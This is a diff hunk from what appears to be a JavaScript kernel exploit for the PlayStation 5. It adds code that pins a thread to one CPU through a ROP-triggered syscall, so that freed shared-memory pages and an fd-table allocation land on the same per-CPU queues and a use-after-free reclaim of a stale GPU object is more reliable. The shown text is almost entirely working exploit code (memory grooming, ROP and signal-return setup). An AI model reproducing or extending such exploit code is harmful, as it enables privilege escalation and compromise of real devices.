@@ -3035,6 +3035,19 @@ return;
       return;
     }
 
+    // Pin this thread to an allowed userland CPU (CPU 9; cpuset mask is 16
+    // bytes on PS5) so the shm page frees and the fd-table malloc stay on the
+    // same per-CPU page queues. Without this the reclaim can miss.
+    for (let i = 0; i < 16; i += 8) stage_write64(stage_view, p12_map_off + 0x800 + i, i === 0 ? 512n : 0n);
+    p12_frame(488, 3, 1, 0xffffffffffffffffn, 16, stage.backing + p12_map_off + 0x800, 0);
+    seed_result(RESULT_OFF);
+    seed_result(SIGFAIL_OFF);
+    setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
+    probePreWait('p12fd-cpupin');
+    triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+    const p12fdPinL = stage_view.getUint32(RESULT_OFF, true), p12fdPinH = stage_view.getUint32(RESULT_OFF + 4, true);
+    probePost('p12fd-cpupin', `res=0x${hex32(p12fdPinH)}${hex32(p12fdPinL)}`);
+
     // ==== Session 100: fd-table reclaim of stale GPU victim via 2048-entry grow ====
     const P12FD_CHAIN = p12_map_off + 0x4000;
     if (P12FD_CHAIN + 0x4f00 > 0x20000) { verdict('P12FD_CHAIN_SPACE_FAIL', 'fail'); return; }
